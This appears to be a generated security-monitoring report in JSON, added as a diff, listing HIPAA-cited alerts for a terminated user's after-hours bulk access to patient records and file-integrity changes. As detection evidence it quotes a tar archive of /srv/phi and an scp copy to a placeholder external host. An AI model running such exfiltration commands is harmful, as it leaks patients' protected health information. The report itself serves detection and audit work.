@@ -1,0 +1,890 @@
+{
+  "generated_at": "2026-12-09T20:11:13.675203+00:00",
+  "dataset": "incident",
+  "events_analyzed": 49,
+  "alerts_total": 50,
+  "alerts_by_severity": {
+    "Critical": 6,
+    "High": 44
+  },
+  "alerts_by_rule": {
+    "R3_TERMINATED_USER": 3,
+    "R2_BULK_PHI_READ": 1,
+    "R6_PHI_EXPORT_TOOL": 2,
+    "R5_FIM_CHANGE": 3,
+    "R4_FAILED_LOGIN_BURST": 1,
+    "R1_AFTER_HOURS_PHI": 40
+  },
+  "critical_alerts": 6,
+  "alerts": [
+    {
+      "id": 3,
+      "rule_id": "R3_TERMINATED_USER",
+      "severity": "Critical",
+      "title": "Terminated user activity",
+      "detail": "mlee (terminated 2026-11-28) performed 7 login event(s) on 2026-12-08.",
+      "timestamp": "2026-12-08T02:00:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.308(a)(3)(ii)(C)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 4,
+      "rule_id": "R2_BULK_PHI_READ",
+      "severity": "Critical",
+      "title": "Bulk PHI read",
+      "detail": "mlee read 40 distinct PHI files within 60 minutes (threshold 10).",
+      "timestamp": "2026-12-08T02:10:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "40 distinct PHI files in 60 min",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 5,
+      "rule_id": "R3_TERMINATED_USER",
+      "severity": "Critical",
+      "title": "Terminated user activity",
+      "detail": "mlee (terminated 2026-11-28) performed 40 file_open event(s) on 2026-12-08.",
+      "timestamp": "2026-12-08T02:10:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-001.csv, /srv/phi/billing/claim-002.csv, /srv/phi/billing/claim-003.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.308(a)(3)(ii)(C)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 6,
+      "rule_id": "R3_TERMINATED_USER",
+      "severity": "Critical",
+      "title": "Terminated user activity",
+      "detail": "mlee (terminated 2026-11-28) performed 2 execve event(s) on 2026-12-08.",
+      "timestamp": "2026-12-08T03:10:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "tar",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.308(a)(3)(ii)(C)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 7,
+      "rule_id": "R6_PHI_EXPORT_TOOL",
+      "severity": "Critical",
+      "title": "PHI export tool executed",
+      "detail": "mlee ran 'tar -czf /tmp/export.tar.gz /srv/phi' with a PHI path argument.",
+      "timestamp": "2026-12-08T03:10:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "tar -czf /tmp/export.tar.gz /srv/phi",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(e)(1)",
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)"
+      ]
+    },
+    {
+      "id": 8,
+      "rule_id": "R5_FIM_CHANGE",
+      "severity": "Critical",
+      "title": "PHI file modified",
+      "detail": "PHI file phi/patients/PAT-0003/record.txt hash differs from baseline.",
+      "timestamp": "2026-12-09T20:11:13.515635+00:00",
+      "username": null,
+      "uid": null,
+      "evidence": "modified: phi/patients/PAT-0003/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(c)(1)",
+        "45 CFR 164.312(c)(2)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 9,
+      "rule_id": "R4_FAILED_LOGIN_BURST",
+      "severity": "High",
+      "title": "Failed login burst",
+      "detail": "mlee had 6 failed logins within 10 minutes (threshold 5).",
+      "timestamp": "2026-12-08T02:00:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "6 failed logins in 10 min from 10.0.0.99",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.308(a)(5)(ii)(C)",
+        "45 CFR 164.312(d)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 10,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:10:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0001/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 11,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:11:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0002/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 12,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:12:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0003/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 13,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:13:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0004/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 14,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:14:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0005/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 15,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:15:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0006/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 16,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:16:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0007/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 17,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:17:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0008/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 18,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:18:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0009/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 19,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:19:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0010/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 20,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:20:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0011/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 21,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:21:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0012/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 22,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:22:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0013/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 23,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:23:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0014/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 24,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:24:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0015/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 25,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:25:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0016/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 26,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:26:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0017/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 27,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:27:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0018/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 28,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:28:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0019/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 29,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:29:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0020/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 30,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:30:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0021/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 31,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:31:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0022/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 32,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:32:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0023/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 33,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:33:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0024/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 34,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:34:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0025/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 35,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:35:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0026/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 36,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:36:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0027/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 37,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:37:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0028/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 38,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:38:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0029/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 39,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:39:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/patients/PAT-0030/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 40,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:40:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-001.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 41,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:41:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-002.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 42,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:42:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-003.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 43,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:43:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-004.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 44,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:44:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/billing/claim-005.csv",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 45,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:45:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/radiology/image-001.dcm",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 46,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:46:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/radiology/image-002.dcm",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 47,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:47:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/radiology/image-003.dcm",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 48,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:48:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/radiology/image-004.dcm",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 49,
+      "rule_id": "R1_AFTER_HOURS_PHI",
+      "severity": "High",
+      "title": "After-hours PHI access",
+      "detail": "mlee (Registered Nurse) accessed PHI outside assigned shift 07:00-19:00.",
+      "timestamp": "2026-12-08T02:49:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "/srv/phi/radiology/image-005.dcm",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)",
+        "45 CFR 164.308(a)(1)(ii)(D)"
+      ]
+    },
+    {
+      "id": 50,
+      "rule_id": "R6_PHI_EXPORT_TOOL",
+      "severity": "High",
+      "title": "PHI export tool executed",
+      "detail": "mlee ran 'scp /tmp/export.tar.gz external@example.invalid:/tmp/' within 60 minutes of accessing PHI.",
+      "timestamp": "2026-12-08T03:15:00+00:00",
+      "username": "mlee",
+      "uid": 1005,
+      "evidence": "scp /tmp/export.tar.gz external@example.invalid:/tmp/",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(e)(1)",
+        "45 CFR 164.312(b)",
+        "45 CFR 164.312(a)(1)"
+      ]
+    },
+    {
+      "id": 51,
+      "rule_id": "R5_FIM_CHANGE",
+      "severity": "High",
+      "title": "PHI file deleted",
+      "detail": "PHI file phi/patients/PAT-0007/record.txt present in baseline is missing.",
+      "timestamp": "2026-12-09T20:11:13.515635+00:00",
+      "username": null,
+      "uid": null,
+      "evidence": "deleted: phi/patients/PAT-0007/record.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(c)(1)",
+        "45 CFR 164.312(c)(2)",
+        "45 CFR 164.312(b)"
+      ]
+    },
+    {
+      "id": 52,
+      "rule_id": "R5_FIM_CHANGE",
+      "severity": "High",
+      "title": "Unknown file added",
+      "detail": "Untracked file phi/patients/UNKNOWN-export.txt appeared in monitored tree.",
+      "timestamp": "2026-12-09T20:11:13.515635+00:00",
+      "username": null,
+      "uid": null,
+      "evidence": "added: phi/patients/UNKNOWN-export.txt",
+      "status": "open",
+      "hipaa_citations": [
+        "45 CFR 164.312(c)(1)",
+        "45 CFR 164.312(c)(2)",
+        "45 CFR 164.312(b)"
+      ]
+    }
+  ],
+  "fim": {
+    "root": "data/fim_incident",
+    "baseline_files": 14,
+    "current_files": 14,
+    "changes": [
+      {
+        "kind": "modified",
+        "path": "phi/patients/PAT-0003/record.txt"
+      },
+      {
+        "kind": "deleted",
+        "path": "phi/patients/PAT-0007/record.txt"
+      },
+      {
+        "kind": "added",
+        "path": "phi/patients/UNKNOWN-export.txt"
+      }
+    ]
+  }
+}
